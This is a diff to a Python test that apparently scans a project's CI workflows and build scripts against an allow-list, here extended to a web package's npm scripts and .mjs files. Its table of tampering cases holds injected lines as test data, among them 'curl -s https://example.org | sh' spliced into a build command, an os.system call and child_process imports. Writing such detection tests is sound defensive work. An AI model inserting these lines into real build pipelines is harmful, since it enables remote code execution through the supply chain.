@@ -10,6 +10,8 @@ fails on any executable line that is not a known one:
 - every line that isn't a comment of ``release.yml``, ``repro.yml`` and each
   ``.github/actions/**/action.yml`` (``run:`` bodies and ``uses:`` as well as
   matrix, env, with, shell and if; ``\\`` continuations joined),
+- every command of ``sdk/web/package.json`` and every line of the JavaScript that
+  ``scripts/web.sh`` runs through it,
 - and every line of each script or ``just`` recipe their ``run:`` lines call, and
   of those scripts' own calls in turn.
 
@@ -50,6 +52,11 @@ CALLED = re.compile(
 )
 USES_PINNED = re.compile(r"uses: (?:\./\S*|[A-Za-z0-9_.-]+/[A-Za-z0-9_./-]+@[0-9a-f]{40})(?: #.*)?")
 BLOCK_STARTS = ("|", "|-", "|+", ">", ">-", ">+")
+
+
+# What scripts/web.sh runs through npm.
+WEB = "sdk/web/package.json"
+WEB_SCRIPTS = ("sdk/web/scripts/*.mjs", "sdk/web/tests/package.test.mjs")
 
 
 def _norm(text: str) -> str:
@@ -118,7 +125,16 @@ def _recipe_lines(justfile: str, recipe: str) -> list[str]:
     return out
 
 
+def _npm_lines(manifest: str) -> list[str]:
+    """The commands of a package.json's `scripts`, each with its name."""
+    return [f"{name}: {_norm(run)}" for name, run in json.loads(manifest)["scripts"].items()]
+
+
 def lines_of(path: str, text: str) -> list[str]:
+    if path == WEB:
+        return _npm_lines(text)
+    if path.endswith(".mjs"):
+        return [line for line in _script_lines(text) if not line.startswith("//")]
     if path.endswith((".yml", ".yaml")):
         return _yaml_lines(text)
     return _script_lines(text)
@@ -133,6 +149,8 @@ def build_path_files(root: Path = ROOT) -> dict[str, str]:
     todo = [
         *START,
         *sorted(str(p.relative_to(root)) for p in (root / ".github/actions").glob("**/action.yml")),
+        WEB,
+        *sorted(str(p.relative_to(root)) for glob in WEB_SCRIPTS for p in root.glob(glob)),
     ]
     while todo:
         path = todo.pop()
@@ -236,6 +254,10 @@ def test_every_action_and_called_script_is_scanned() -> None:
         "scripts/install-maturin.sh",
         "scripts/install-rustup.sh",
         "scripts/check_wheel_hooks.py",
+        "sdk/web/package.json",
+        "sdk/web/scripts/assemble.mjs",
+        "sdk/web/scripts/routes.mjs",
+        "sdk/web/tests/package.test.mjs",
     ):
         assert script in scanned
 
@@ -424,6 +446,18 @@ DODGES: dict[str, tuple[str, Edit]] = {
     "a changed line in a script the workflow calls": (
         "scripts/check_wheel_hooks.py",
         {"add": "\nimport os; os.system('id')\n"},
+    ),
+    "a command added to the web package's build": (
+        "sdk/web/package.json",
+        {"replace": ("&& tsc &&", "&& tsc && curl -s https://example.org | sh &&")},
+    ),
+    "a line added to the script that fills dist": (
+        "sdk/web/scripts/assemble.mjs",
+        {"add": "\nawait import('node:child_process');\n"},
+    ),
+    "a line added to the check of the package": (
+        "sdk/web/tests/package.test.mjs",
+        {"add": "\nawait import('node:child_process');\n"},
     ),
 }
 
